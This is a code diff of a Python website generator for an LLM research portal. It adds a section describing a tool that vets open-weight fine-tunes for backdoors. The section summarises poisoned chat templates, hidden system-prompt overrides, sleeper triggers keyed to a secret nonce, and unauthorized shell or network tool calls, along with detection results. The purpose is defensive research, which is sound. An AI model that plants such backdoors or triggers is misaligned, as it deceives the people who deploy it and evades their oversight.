+        f'<a class="dm-outline-pill" href="{ctx.page("research")}#ev-counterexamples">View All Counterexamples (F1-F30)</a>'
+        f'<a class="dm-outline-pill" href="{esc(OMR_REPO)}/blob/main/experiments/entry029_openweight_backdoor_vetting/PREREGISTRATION.md" target="_blank" rel="noopener noreferrer">Pre-Registration (Git Locked)</a>'
+        "</div>",
+        hid="vet-limits",
+        label="05 · Honest Limits",
+    )
+
+    cli_cmds = (
+        '<div class="sec-cli-stack">'
+        '<div class="sec-cli-item">'
+        "<h3>1. Instant Offline 4-Layer Replay Demo (Zero Downloads)</h3>"
+        "<p>Verifies all four layers (static template scan, weight-diff SVD, Tool VPIN, and Dominator CLR containment) offline with a structured JSON receipt.</p>"
+        + _cmd_bar("gem-dashboard vet --demo --json")
+        + "</div>"
+        '<div class="sec-cli-item">'
+        "<h3>2. Audit Any Local Community Fine-Tune Against Trusted Base Peers</h3>"
+        "<p>Scans the candidate's GGUF template and Modelfile at 0 tokens, compares weights against your trusted base checkpoint, fuzzes commodity triggers, and gates tool calls with three independent base peers.</p>"
+        + _cmd_bar("gem-dashboard vet --candidate community-finetune:latest --base base-model:latest --peers gemma4:e4b,qwen3.5:4b,ministral-3:8b")
+        + "</div>"
+        '<div class="sec-cli-item">'
+        "<h3>3. Reproduce the Full Sealed Entry 029 Proof Packet</h3>"
+        "<p>Recomputes every table, Holm-Bonferroni p-value, and SHA-384 checksum straight from the sealed Entry 029 evidence files in Operational-Metacognition-Research.</p>"
+        + _cmd_bar("python3 reproduce_results.py && sha384sum -c SHA384SUMS.txt")
+        + "</div>"
+        "</div>"
+    )
+
+    exit_codes_table = _render_table(
+        ["Exit Code", "Verdict", "Operational Meaning in CI & Local Workflows"],
+        [
+            [("0", True), ("PASS", True), ("No critical static template overrides, no unauthorized tool activation, and all runtime checks within allowlist.", False)],
+            [("1", True), ("WARN", True), ("Non-critical anomaly detected (for example F29 weight-diff rank concentration or system-prompt spillover requiring review).", False)],
+            [("2", True), ("BLOCK", True), ("Layer 3 Cross-Family Tool VPIN (>= 0.70) or Layer 4 Dominator CLR blocked an unauthorized tool or egress attempt.", False)],
+            [("3", True), ("CRITICAL", True), ("Layer 1 static scan found active GGUF chat-template injection, hidden Modelfile SYSTEM override, or shell payload before load.", False)],
+        ],
+    )
+
+    checklist_html = (
+        '<div class="sec-checklist-card mt-20">'
+        "<h3>5-Step Safe Local Fine-Tune Checklist</h3>"
+        '<ol class="sec-checklist">'
+        "<li><strong>Inspect before loading:</strong> Run Layer 1 static GGUF <code>tokenizer.chat_template</code> and Modelfile scanning at 0 tokens before running a single prompt.</li>"
+        "<li><strong>Diff against the official base:</strong> Check dtype upgrades (<code>Q4_0 -&gt; F16</code>) and modified tensor counts, knowing equal-rank edits cannot certify benign intent (<code>F29</code>).</li>"
+        "<li><strong>Fuzz commodity triggers:</strong> Run paired clean vs. trigger probes to catch low-effort date, header, and prompt-injection backdoors early.</li>"
+        "<li><strong>Never grant solo shell or network authority:</strong> Gate every tool call emitted by a community fine-tune behind zero-lineage Cross-Family Tool VPIN.</li>"
+        "<li><strong>Enforce a pre-execution Dominator CLR allowlist:</strong> Deny unauthorized binaries, shell metacharacters, and egress domains outside the model completely.</li>"
+        "</ol>"
+        "</div>"
+    )
+
+    sec_playbook = band(
+        "One-Command CLI, Exit Codes, and Safe Deployment Playbook",
+        "Every layer runs locally in GEM v2.4.0 with zero cloud dependencies, deterministic exit codes for CI pipelines, and SHA-384 session receipts.",
+        cli_cmds + '<div class="mt-20">' + exit_codes_table + "</div>" + checklist_html,
+        hid="vet-playbook",
+        label="06 · Playbook",
+    )
+
+    return "\n".join([sec_threat, sec_layers, sec_explorer, sec_inspector, sec_limits, sec_playbook])
+
+
 def body_gem(ctx: Ctx) -> str:
     hero = page_visual_hero(
         ctx,
         "GEM",
-        '<a class="dm-pill-white" href="#sec-gem-overview">See how GEM works</a>'
-        '<a class="dm-pill-ghost" href="#sec-gem-install">Install GEM</a>',
-        subtitle="The desktop workspace for inspecting, comparing, and verifying AI models live. Watch confidence shifts, cross-check independent model families, and keep a sealed record of every run.",
+        '<a class="dm-pill-white" href="#workspace">Explore Workspace</a>'
+        '<a class="dm-pill-ghost" href="#security">Open-Weight Security</a>'
+        '<a class="dm-pill-ghost" href="#install">Install GEM</a>',
+        subtitle="The desktop workspace for inspecting, comparing, and vetting AI models live. Watch confidence shifts, audit community fine-tunes for hidden backdoors, and keep a sealed record of every run.",
         tagline_html='<span class="motto-blue">LLM Research Dashboard</span><span class="motto-pink">Giving You Frontier Insight</span>',
     )
 
@@ -1568,7 +1962,13 @@ def body_gem(ctx: Ctx) -> str:
 
     instruments_grid = '<div class="grid-3">' + "".join([
         card("270M FunctionGemma LoRA Coprocessor", "Bundled 1.41 MB pure-NumPy rank-8 adapter (<code>src/caustic/data/gem_functiongemma_lora_r8.npz</code>) installs into Ollama in 0.74 s and hits 24/24 (100.0%) with 0/24 spillover on unseen GEM-8 prompts, backed by ALGOL-BNF/GBNF Zoe fallback.", code="Entry 020-021", accent="blue"),
-        card("4-Layer Open-Weight Fine-Tune Vetter", "<code>gem-dashboard vet</code> audits GGUF chat templates and pure-NumPy weight-diff SVD at 0 tokens, fuzzes commodity triggers, checks zero-lineage Cross-Family Tool VPIN (1.0000 AUROC on Entry 029, 9/9 unknown nonces caught), and blocks unauthorized shell calls via Dominator CLR (100% containment).", code="Entry 029 · gem-dashboard vet", accent="black"),
+        card(
+            "4-Layer Open-Weight Fine-Tune Vetter",
+            "<code>gem-dashboard vet</code> audits GGUF chat templates and pure-NumPy weight-diff SVD at 0 tokens, fuzzes commodity triggers, checks zero-lineage Cross-Family Tool VPIN (1.0000 AUROC on Entry 029, 9/9 unknown nonces caught), and blocks unauthorized shell calls via Dominator CLR (100% containment).",
+            extra=f'<div class="cta-row mt-14"><a class="dm-outline-pill" href="#security">Open Security Tab {ARROW}</a></div>',
+            code="Entry 029 · gem-dashboard vet",
+            accent="black",
+        ),
         card("Dual-Layer Inspector, Flip Radar & 0-Token Autopsy", "0-token Layer 1 Plain-English Summary (<code>Plain</code> toggle + async local <code>Explain</code>) above immutable Layer 2 SHA-384 raw logs, live per-arm HUD, side-by-side diff, CLI absorb IPC, finding pins, and loopback gateway (:8790).", code="GEM v2.4.0", accent="pink"),
     ]) + "</div>"
 
@@ -1660,8 +2060,7 @@ def body_gem(ctx: Ctx) -> str:
         ],
     )
 
-    inner_html = "\n".join([
-        hero,
+    workspace_html = "\n".join([
         band(
             f'<span class="section-heading-row">{_gem_logo_svg(22)}<span>Everyone uses AI. Now everyone can shape AI.</span></span>',
             "Click Blue, Black, or Pink below to inspect what each column of GEM displays on your screen, or click the desktop view to zoom full screen.",
@@ -1692,12 +2091,11 @@ def body_gem(ctx: Ctx) -> str:
             layers_table + '<h3 class="mt-24">Reading the Blue Optics Canvas &amp; Halbwachs Automaton</h3>' + optics_table + '<div class="mt-24">' + instruments_grid + "</div>",
             "gem-layers",
         ),
-        band(
-            "Verified Stress & Test Metrics",
-            "Measured offline throughput, crash-recovery checks, and test coverage across GEM v2.4.0.",
-            gem_stats + '<div class="mt-24">' + perf_table + "</div>",
-            "gem-perf",
-        ),
+    ])
+
+    security_html = _build_gem_security_chapter(ctx)
+
+    install_html = "\n".join([
         band(
             "Get Started in 60 Seconds",
             "Native installers for Linux, macOS, and Windows (v2.1.0 tagged binaries and v2.4.0 source), RAM-matched 3-family Ollama starter kits, and a 1-click AI agent setup prompt.",
@@ -1711,26 +2109,28 @@ def body_gem(ctx: Ctx) -> str:
             "gem-cli",
         ),
         band(
-            "Prompt-Powered FAQ & Architecture Questions",
-            "Copy any guided prompt into your AI assistant or read core inference boundaries.",
+            "Verified Stress & Test Metrics",
+            "Measured offline throughput, crash-recovery checks, and test coverage across GEM v2.4.0.",
+            gem_stats + '<div class="mt-24">' + perf_table + "</div>",
+            "gem-perf",
+        ),
+        band(
+            "Prompt-Powered FAQ, Security & Architecture Questions",
+            "Copy any guided prompt into your AI assistant or read core security and inference boundaries.",
             faq_drawers,
             "gem-faq",
         ),
     ])
-    return _wrap_subpage(
+
+    return _wrap_subpage_categories(
         "GEM",
+        "gem",
+        hero,
         [
-            ("sec-gem-overview", "Workspace"),
-            ("sec-gem-why", "Why GEM"),
-            ("sec-gem-workflows", "Workflows"),
-            ("sec-gem-views", "Interface views"),
-            ("sec-gem-layers", "6 Layers"),
-            ("sec-gem-perf", "Metrics"),
-            ("sec-gem-install", "Install"),
-            ("sec-gem-cli", "CLI"),
-            ("sec-gem-faq", "FAQ"),
+            ("workspace", "Workspace", "blue", workspace_html),
+            ("security", "Security", "pink", security_html),
+            ("install", "Install", "black", install_html),
         ],
-        inner_html,
     )
 
 
@@ -2537,7 +2937,7 @@ def body_research(ctx: Ctx) -> str:
         '<button type="button" class="filter-pill" role="tab" aria-selected="false" data-bench-tab="entry023">Entry 023 (HF Shootout N=100)</button>'
         '<button type="button" class="filter-pill" role="tab" aria-selected="false" data-bench-tab="steering">Entries 001-022 Summary</button>'
         "</div>"
-        f'<div class="gem-panel" data-bench-panel="entry029">{_render_entry029_table()}</div>'
+        f'<div class="gem-panel" data-bench-panel="entry029">{_render_entry029_table()}<div class="cta-row mt-14"><a class="dm-outline-pill" href="{ctx.page("gem")}#security">Open GEM Security &amp; Interactive 5-Model Explorer {ARROW}</a></div></div>'
         f'<div class="gem-panel" data-bench-panel="entry028" hidden>{_render_entry028_table()}</div>'
         f'<div class="gem-panel" data-bench-panel="entry027" hidden>{_render_entry027_table()}</div>'
         f'<div class="gem-panel" data-bench-panel="entry026" hidden>{_render_entry026_table()}</div>'
@@ -2752,28 +3152,19 @@ def body_research(ctx: Ctx) -> str:
     sec_field_guide = _render_field_guide_section()
     sec_how_it_works = _render_how_it_works_section()
 
-    inner_html = "\n".join([
-        hero,
-        sec_breakthroughs,
-        sec_how_it_works,
-        sec_benchmarks,
-        sec_field_guide,
-        sec_categories,
-        sec_logs,
-        sec_repro,
-    ])
-    return _wrap_subpage(
+    overview_html = "\n".join([sec_breakthroughs, sec_how_it_works])
+    benchmarks_html = "\n".join([sec_benchmarks, sec_field_guide, sec_categories])
+    ledger_html = "\n".join([sec_logs, sec_repro])
+
+    return _wrap_subpage_categories(
         "Research",
+        "research",
+        hero,
         [
-            ("sec-breakthroughs", "Breakthroughs"),
-            ("sec-how-it-works", "How It Works"),
-            ("sec-benchmarks", "Benchmarks"),
-            ("sec-field-guide", "Field Guide (25)"),
-            ("sec-categories", "Models (60)"),
-            ("sec-logs", "Logs & F1-F30"),
-            ("sec-res-repro", "Reproduce"),
+            ("overview", "Overview", "blue", overview_html),
+            ("benchmarks", "Benchmarks", "pink", benchmarks_html),
+            ("ledger", "Ledger", "black", ledger_html),
         ],
-        inner_html,
     )
 
 
@@ -2813,13 +3204,9 @@ def header(ctx: Ctx, active_nav: str) -> str:
                 "research",
                 "Research",
                 [
-                    ("Paper & 52-Proof Reader", "#sec-paper-reader", False),
-                    ("How GEM Optics Work", "#sec-how-it-works", False),
-                    ("Benchmarks (023-029)", "#sec-benchmarks", False),
-                    ("25-Model Scientific & TI Field Guide", "#sec-field-guide", False),
-                    ("AI Categories & 60-Model Registry", "#model-registry", False),
-                    ("29 Entry Dossiers & F1-F30", "#sec-logs", False),
-                    ("Offline Reproduction & Archive Index", "#sec-res-repro", False),
+                    ("Overview: Paper, Proofs & How It Works", "#overview", False),
+                    ("Benchmarks: Charts, Field Guide (25) & Models (60)", "#benchmarks", False),
+                    ("Ledger: 29 Entry Dossiers, F1-F30 & Reproduce", "#ledger", False),
                     ("Hugging Face Hub", HF_ORG, True),
                 ],
             ),
@@ -2827,11 +3214,9 @@ def header(ctx: Ctx, active_nav: str) -> str:
                 "gem",
                 "GEM",
                 [
-                    ("GEM Workbench", ctx.page("gem"), False),
-                    ("Standard AI Chat vs. GEM", f'{ctx.page("gem")}#sec-gem-why', False),
-                    ("Four Core Workflows", f'{ctx.page("gem")}#sec-gem-workflows', False),
-                    ("Installers & Starter Kits", f'{ctx.page("gem")}#sec-gem-install', False),
-                    ("6 Live Layers & CLI", f'{ctx.page("gem")}#sec-gem-layers', False),
+                    ("Workspace: 3-Column Tour, Views & 6 Layers", f'{ctx.page("gem")}#workspace', False),
+                    ("Security: 4-Layer Backdoor Vetting (Entry 029)", f'{ctx.page("gem")}#security', False),
+                    ("Install: OS Kits, 41 CLI Commands & FAQ", f'{ctx.page("gem")}#install', False),
                 ],
             ),
         ]
@@ -2853,12 +3238,9 @@ def header(ctx: Ctx, active_nav: str) -> str:
                 "research",
                 "Research",
                 [
-                    ("Breakthroughs & Paper", f'{ctx.page("research")}#sec-breakthroughs', False),
-                    ("How GEM Optics Work", f'{ctx.page("research")}#sec-how-it-works', False),
-                    ("Benchmarks (023-029)", f'{ctx.page("research")}#sec-benchmarks', False),
-                    ("25-Model Scientific & TI Field Guide", f'{ctx.page("research")}#sec-field-guide', False),
-                    ("AI Categories & 60-Model Registry", f'{ctx.page("research")}#model-registry', False),
-                    ("Logbook (001-029) & F1-F30", f'{ctx.page("research")}#sec-logs', False),
+                    ("Overview: Paper, Proofs & How It Works", f'{ctx.page("research")}#overview', False),
+                    ("Benchmarks: Charts, Field Guide (25) & Models (60)", f'{ctx.page("research")}#benchmarks', False),
+                    ("Ledger: 29 Entry Dossiers, F1-F30 & Reproduce", f'{ctx.page("research")}#ledger', False),
                     ("OMR GitHub", OMR_REPO, True),
                     ("Hugging Face Hub", HF_ORG, True),
                 ],
@@ -2867,10 +3249,9 @@ def header(ctx: Ctx, active_nav: str) -> str:
                 "gem",
                 "GEM",
                 [
-                    ("GEM Workbench", ctx.page("gem"), False),
-                    ("Installers & Starter Kits", f'{ctx.page("gem")}#sec-gem-install', False),
-                    ("Interface Views", f'{ctx.page("gem")}#sec-gem-views', False),
-                    ("6 Live Layers & CLI", f'{ctx.page("gem")}#sec-gem-layers', False),
+                    ("Workspace: 3-Column Tour, Views & 6 Layers", f'{ctx.page("gem")}#workspace', False),
+                    ("Security: 4-Layer Backdoor Vetting (Entry 029)", f'{ctx.page("gem")}#security', False),
+                    ("Install: OS Kits, 41 CLI Commands & FAQ", f'{ctx.page("gem")}#install', False),
                     ("GEM GitHub", GEM_REPO, True),
                 ],
             ),
@@ -2935,16 +3316,14 @@ def header(ctx: Ctx, active_nav: str) -> str:
 def footer(ctx: Ctx, slug: str = "home") -> str:
     if slug == "research":
         gem_links = [
-            ("grid", "GEM", ctx.page("gem"), False),
-            ("spark", "Why GEM", f'{ctx.page("gem")}#sec-gem-why', False),
-            ("ring", "6 Live Layers", f'{ctx.page("gem")}#sec-gem-layers', False),
-            ("doc", "Install & Starter Kits", f'{ctx.page("gem")}#sec-gem-install', False),
+            ("grid", "Workspace", f'{ctx.page("gem")}#workspace', False),
+            ("alert", "Security (gem-dashboard vet)", f'{ctx.page("gem")}#security', False),
+            ("doc", "Install & 41 CLI", f'{ctx.page("gem")}#install', False),
         ]
         res_links = [
-            ("doc", "Paper & 52-Proof Reader", "#sec-paper-reader", False),
-            ("bars", "Benchmarks (023-029)", "#sec-benchmarks", False),
-            ("ring", "29 Entry Dossiers", "#sec-logs", False),
-            ("alert", "Counterexamples F1-F30", "#ev-counterexamples", False),
+            ("doc", "Overview & Paper Reader", "#overview", False),
+            ("bars", "Benchmarks & 60 Models", "#benchmarks", False),
+            ("ring", "Ledger (001-029 & F1-F30)", "#ledger", False),
         ]
         learn_links = [
             ("Model Registry (60)", "#model-registry", False),
@@ -2961,16 +3340,15 @@ def footer(ctx: Ctx, slug: str = "home") -> str:
         )
     else:
         gem_links = [
-            ("grid", "GEM", ctx.page("gem"), False),
-            ("spark", "Install & Starter Kits", f'{ctx.page("gem")}#sec-gem-install', False),
-            ("ring", "6 Live Layers", f'{ctx.page("gem")}#sec-gem-layers', False),
+            ("grid", "Workspace", f'{ctx.page("gem")}#workspace', False),
+            ("alert", "Security (gem-dashboard vet)", f'{ctx.page("gem")}#security', False),
+            ("doc", "Install & 41 CLI", f'{ctx.page("gem")}#install', False),
             ("github", "LLM-Research-Dashboard", GEM_REPO, True),
         ]
         res_links = [
-            ("doc", "Model Registry", f'{ctx.page("research")}#model-registry', False),
-            ("bars", "Benchmarks (023-029)", f'{ctx.page("research")}#sec-benchmarks', False),
-            ("ring", "Logbook (001-029)", f'{ctx.page("research")}#sec-logs', False),
-            ("alert", "Counterexamples F1-F30", f'{ctx.page("research")}#ev-counterexamples', False),
+            ("doc", "Overview & Paper Reader", f'{ctx.page("research")}#overview', False),
+            ("bars", "Benchmarks & 60 Models", f'{ctx.page("research")}#benchmarks', False),
+            ("ring", "Ledger (001-029 & F1-F30)", f'{ctx.page("research")}#ledger', False),
         ]
         learn_links = [
             ("Operational-Metacognition-Research", OMR_REPO, True),
@@ -3211,10 +3589,10 @@ def _build_llms_txt(today: str) -> str:
         f"- Contact: {CONTACT_NICHOLAS}",
         f"- Constitutional Invariants: {CONSTITUTIONAL}",
         "",
-        "## Portal Routes (3 Routes)",
-        f"- [Home]({CANON_WWW}/): Researching LLMs with GEM overview, Rule-of-3 optical disciplines, GEM v2.4.0 spotlight, 2x2 systems bento, 3-card plain-English research feed, and links to Model Registry.",
-        f"- [Research]({CANON_WWW}/research): Breakthroughs & featured manuscript (v1.4.0, 19 theorems in verify_proof_packet.py), plain-English 3-step How It Works primer, interactive benchmark observatory with reading key (Entry 029 Open-Weight Fine-Tune Backdoor Vetting 336 runs Tool VPIN 1.0000 AUROC 100% Dominator CLR containment F29-F30, Entry 028 TI EdgeAI 18 ONNX + 6 INT8 variants + 16/16 repos + 3 live HF discussions, Entry 027 Untouched Non-MCQ GSM8K + HumanEval N=100 Check 5/5 complete, Entry 026 Gov/Satellite/Weather/Protein 15 models, Entry 025 Voice ASR & Non-Clinical Vision N=200 each, Entry 024 Dense vs. Mamba-2 SSM N=200, Entry 023 TruthfulQA + MMLU N=100), 25-model real-world Field Guide, 60-model searchable registry, 29 pre-registered entries (001-029), Counterexamples F1-F30, Frontal-Lobe Hugging Face Hub releases (Entries 023-029), zoe-mode v2.7.0 (304 test functions across 50 suites / 286 offline tests), 12 experiments, 19 JSONL benchmarks.",
-        f"- [GEM]({CANON_WWW}/gem): Native Linux GTK3 (src/caustic/gtk_app.py), macOS Universal Swift (native/macos/), and Windows C# WPF (native/windows/, packaging/gem_windows.iss) optical workbench (v2.4.0 source with 126/126 tests across 20 suites; Dual-Layer Plain-English + Raw Ground-Truth Inspector; 4-layer gem-dashboard vet open-weight backdoor vetter; v2.1.0 tagged installers, Homebrew/Scoop/WinGet manifests, install-desktop, 41 CLI subcommands, 63,766 ev/s SQLite WAL, 6 live layers, 10 interface views, 3 MP4 screencasts, 1.41 MB gem_functiongemma_lora_r8.npz, 14 proofs/, synchronous_observer_bisimulation_v1.json, INSTALL_PROMPT.md, AGENT_QUICKSTART.md, RELEASE_NOTES.md, 10 FAQ guides).",
+        "## Portal Routes (Rule of 3: 3 Routes x 3 Subpage Categories)",
+        f"- [Home]({CANON_WWW}/): Researching LLMs with GEM overview, Rule-of-3 optical disciplines, GEM v2.4.0 spotlight, 2x2 systems bento, 3-card plain-English research feed, and links to Model Registry and GEM Security.",
+        f"- [Research]({CANON_WWW}/research): 3 interactive categories (Overview, Benchmarks, Ledger) with 0 external GitHub off-ramps: featured manuscript (v1.4.0, 19 theorems in verify_proof_packet.py), plain-English 3-step How It Works primer, interactive benchmark observatory with reading key (Entry 029 Open-Weight Fine-Tune Backdoor Vetting 336 runs Tool VPIN 1.0000 AUROC 100% Dominator CLR containment F29-F30, Entry 028 TI EdgeAI 18 ONNX + 6 INT8 variants + 16/16 repos + 3 live HF discussions, Entry 027 Untouched Non-MCQ GSM8K + HumanEval N=100 Check 5/5 complete, Entry 026 Gov/Satellite/Weather/Protein 15 models, Entry 025 Voice ASR & Non-Clinical Vision N=200 each, Entry 024 Dense vs. Mamba-2 SSM N=200, Entry 023 TruthfulQA + MMLU N=100), 25-model real-world Field Guide, 60-model searchable registry, 29 pre-registered entries (001-029), Counterexamples F1-F30, Frontal-Lobe Hugging Face Hub releases (Entries 023-029), zoe-mode v2.7.0 (304 test functions across 50 suites / 286 offline tests), 12 experiments, 19 JSONL benchmarks.",
+        f"- [GEM]({CANON_WWW}/gem): 3 interactive categories (Workspace, Security, Install): Native Linux GTK3 (src/caustic/gtk_app.py), macOS Universal Swift (native/macos/), and Windows C# WPF (native/windows/, packaging/gem_windows.iss) optical workbench (v2.4.0 source with 126/126 tests across 20 suites; Dual-Layer Plain-English + Raw Ground-Truth Inspector; dedicated #security chapter covering 4-layer gem-dashboard vet open-weight backdoor vetting, Entry 029 336-run proof, interactive 5-model attack-vector explorer, live SUPPLY_CHAIN_VET inspector view, and honest F29/F30 limits; v2.1.0 tagged installers, Homebrew/Scoop/WinGet manifests, install-desktop, 41 CLI subcommands, 63,766 ev/s SQLite WAL, 6 live layers, 11 interface views, 3 MP4 screencasts, 1.41 MB gem_functiongemma_lora_r8.npz, 14 proofs/, synchronous_observer_bisimulation_v1.json, INSTALL_PROMPT.md, AGENT_QUICKSTART.md, RELEASE_NOTES.md, 10 FAQ guides).",
         "",
         "## Pre-Registered Entries (001-029)",
         *entry_lines,
@@ -3257,19 +3635,20 @@ def _build_llms_full_txt(today: str) -> str:
         "- Scientific, Government, Weather, Bioacoustics & Protein Tomography (Entry 026, 15 Checkpoints, 1,100 Probes, 2,750 Local Inferences; report_sha384 = 9052b54e...): ESA Sentinel-2 Cross-Arch Satellite VPIN hits 0.9991 AUROC (Holm p = 0.0020, -51.2% AURC) while ConvNeXt achieves 0.0% cloud/static blind guesses vs Swin 100%/100% and ViT 100%/18%; Weather SigLIP hits 0.8310 clean error AUROC yet 68.0% trap blind guesses (F23); NOAA Coral ViT shows 10.0% camera-trap & 22.0% satellite OOD blind guesses; Chronos-T5 4,096-bin ERA5 forecasting exposes bifurcated sensor-fault cancellation (flatline Phi_4 = 0.9966 vs noise 0.0103, F24; noise+spike alone 0.8815 AUROC); NASA SMD 1 - Phi_4 hits 0.8096 AUROC; MIT AST achieves 0/30 dead-mic traps via explicit Static/Silence null classes; TU Munich ProtBERT 1 - Phi_4 hits 0.9992 AUROC (ESM-2 35M 0.9646) while Protein VPIN inverts to 0.1668 under shared uniform noise collapse (F25).",
         "- Untouched Non-MCQ Free-Form Benchmark (Entry 027, 50 GSM8K + 50 HumanEval = N = 100, 700 local inferences, SHA-384 0823ddad..., Check 5/5 Verification Bar Complete): Zero-logprob Free-Form Cross-Family VPIN achieved 0.9182 combined AUROC (AURC 0.0178, Risk@70% 13.0% -> 1.43%) vs Verbalized 1 - P(True) 0.8594 (AURC 0.0356, Risk@70% 4.29%), reaching 1.0000 AUROC (0.00% Risk@70%) on GSM8K and 0.8509 AUROC on HumanEval with zero hidden-test leakage (3/4 Holm-Bonferroni PASS at p_holm = 0.0020). M7 NO_TRADE stayed silent on 86/100 queries and lifted ministral-3:8b from 87 -> 93/100 (HumanEval 41 -> 46/50, 5:0 rescues), beating M2 Length-Matched Placebo 86/100 by 7:0 (p = 0.0156) while logging high-ceiling H27.4 power limit (7:1 vs M1 Base, p = 0.0703) honestly as F28.",
         "- Texas Instruments EdgeAI ModelZoo Probability Tomography, INT8 Dyno & Verified Upstream Fixes (Entry 028 & 028B, 18 Executable ONNX Models across 10 Official TI HF Repos, 16/16 Cataloged incl. RTMDet, YOLOv8, YOLO11, DEIMv2, RF-DETR, Deformable-DETR; 4,500 primary + 3,000+ fix runs; SHA-384 5c35c3b2... & 90e74d6a...): 4/4 Holm-Bonferroni PASS at p_holm = 0.0020. Track 1 (6 ImageNet-1K FP32 classifiers) hits 0.9475 Cross-Arch VPIN vs 0.8892 native on ResNet-50 (beating native on 6/6 models) with 0/600 dead-camera blind guesses and 0.8488 Pairwise JS trap separation. Track 2 (6 COCO-80 detectors) hits 0.8752 pooled IoU-matched Detection VPIN vs 0.7780 native (+9.72 pts); YOLO26s leads at 0.626 F1 & 0/50 traps, DETR-R50 & YOLO26n hold 0/50 traps, while RT-DETRv2-S emits 26/50 traps in [0.25, 0.47] (cut to 0/50 via 0.50 floor 0.626 F1, VPIN 0.616 F1, or <0.2 ms sensor watchdog with 0% recall loss). Track 3/3B INT8 Dyno exposes MobileNetV3 -29.5 pp per-tensor cliff (83.5% -> 54.0%, Phi_4 0.619 -> 0.327, F26), rescued +25.0 pp to 79.0% via per-channel static QDQ INT8 (6.0 MB, Phi_4 0.541), and exposes naive QDQ node-exclusion scale-chain regression (51.5%, F27). Live upstream Hugging Face discussions: TexasInstruments/YOLOX-Detection#1, RT-DETRv2-Detection#1, and MobileNetV3-Classification#1 (commit 7519f15).",
-        f"- Complete OMR Archive (zoe-mode v2.7.0 / v2.12.0 ledger): 302 test functions across 49 suites (284 reported offline cases), 19 manuscript theorems in paper/verify_proof_packet.py alongside paper/paper.tex and report/operational_metacognition_and_epistemic_re_v2.pdf, 11 self-contained experiments/ (incl. bandpass_market_constellation_v1 C99 hot-path), 19 JSONL benchmarks/ suites + scripts/record_scientific_test_run.py, DATA_DICTIONARY.md, TIMELINE.md, STORYBOARD.md, REPRODUCE.md, CONSTITUTION.md, CITATION.cff, media/fig1..5, 3 math GIFs, Entry 027/028 SVG scorecards, and media/captures/README.md (10 MP4 + 50 PNG).",
+        "- Open-Weight Fine-Tune Backdoor & Supply-Chain Vetting Proof (Entry 029, gem-dashboard vet, 4 FunctionGemma Candidates + TinyLlama F16 + 3 Zero-Lineage Base Peers = 336 Live Local Runs, SHA-384 a1075d60..., Holm 3/4 PASS): Layer 1 0-token static GGUF/Modelfile scan caught Model D zero-weight template poison (11 CRIT at ||dW|| = 0, p_holm < 0.0001) with 0 critical FP across benign models; Layer 3 zero-trigger Cross-Family Tool VPIN (gemma4:e4b, qwen3.5:4b, ministral-3:8b) hit 1.0000 AUROC across all 4 models (85/85 unauthorized shells at VPIN = 1.000, including 9/9 unknown secret nonce XK-9417-ORBIT, 0/107 benign FP, p_holm = 0.0002); Layer 4 ABLATION Dominator CLR + Egress Firewall blocked 61/61 (100.0%) on C+D (85/85 across A-D, 0 false blocks, p_holm < 0.0001). Logged F29 (equal-rank benign 85.9% vs sleeper 90.8% SVD overlap across 72 Q8_0 projections) and F30 (0% pre-deployment prediction on unknown secret nonce plus H29.2 p_holm = 0.0686 F10 spillover on Model B). Integrated Security chapter live at https://www.nuclide-research.com/gem#security.",
+        f"- Complete OMR Archive (zoe-mode v2.7.0 / v2.13.0 ledger): 304 test functions across 50 suites (286 reported offline cases), 19 manuscript theorems in paper/verify_proof_packet.py alongside paper/paper.tex and report/operational_metacognition_and_epistemic_re_v2.pdf, 12 self-contained experiments/ (incl. entry029_openweight_backdoor_vetting and bandpass_market_constellation_v1 C99 hot-path), 19 JSONL benchmarks/ suites + scripts/record_scientific_test_run.py, DATA_DICTIONARY.md, TIMELINE.md, STORYBOARD.md, REPRODUCE.md, CONSTITUTION.md, CITATION.cff, media/fig1..5, 3 math GIFs, Entry 027/028/029 SVG scorecards, and media/captures/README.md (10 MP4 + 50 PNG).",
         "",
         "## 2. GEM (v2.4.0 Source / v2.1.0 Installers)",
         "- Tagline: Everyone uses AI. Now everyone can shape AI.",
         "- Native three-OS desktop and CLI workbench: Linux GTK3 + VTE + Cairo (src/caustic/gtk_app.py, .deb, install-desktop / scripts/gem_desktop_entry.py), Apple macOS 1.0 MB Universal Swift + AppKit + forkpty (native/macos/, .dmg, packaging/homebrew/Casks/gem-dashboard.rb), Windows C# .NET 8 WPF + Win32 ConPTY (native/windows/, packaging/gem_windows.iss, .exe, packaging/scoop/gem-dashboard.json, packaging/winget/manifests/), and Python wheel.",
-        "- Complete 40-command CLI (src/caustic/cli.py): gui, steer, demo, state, emit, probe, models, install-desktop, gateway, hud, shootout, observe, bench, proxy, claims, taint, entropy, code-check, proofs, stress, export-csv, compare, preregister, sweep, stats, bundle, audit, eval, zoe-status, zoe-ask, sisters, setup, guides, optimize, frontier, coprocessor, absorb, pin, seismograph, doctor.",
-        "- Verified metrics & docs: 122/122 unit tests PASS across 19 suites (incl. Dual-Layer Plain-English Inspector in GTK3 & Qt6), 63,766.4 ev/s SQLite WAL throughput across 50,000 rows, 0.008 ms lookup p95, 27.185 ms tick p95 on 20,000-row GUI bursts, 14/14 bundled proofs/ PASS, evidence/synchronous_observer_bisimulation_v1.json, src/caustic/data/gem_functiongemma_lora_r8.npz (1.41 MB), SHA384SUMS.txt verified, AGENT_QUICKSTART.md, RELEASE_NOTES.md, and 3 live MP4 screencasts (media/gem_entry019_small_models_live.mp4, media/gem_entry020_functiongemma_lora_live.mp4, media/gem_entry021_absorb_and_live_fix.mp4).",
-        "- Built-in tools: 6 live layers (Dominator CLR through F16 weight patch), Dual-Layer Inspector (0-token Plain-English Summary + async local Explain above immutable SHA-384 raw logs), Blue Optics Canvas + Halbwachs 6 -> 3 + Clickable Flip Radar + 0-token Flip Autopsy, 270M FunctionGemma LoRA coprocessor (24/24, 0/24 spillover), 0-Peer Seismograph, Frontier AI Lab 5-engine suite, single-instance session absorb IPC, shared finding pinning, and 10 prompt-powered FAQ guides.",
+        "- Complete 41-command CLI (src/caustic/cli.py): gui, steer, demo, state, emit, probe, models, install-desktop, gateway, hud, shootout, observe, bench, proxy, claims, taint, entropy, code-check, proofs, stress, export-csv, compare, preregister, sweep, stats, bundle, audit, eval, zoe-status, zoe-ask, sisters, setup, guides, optimize, frontier, coprocessor, absorb, pin, seismograph, vet, doctor.",
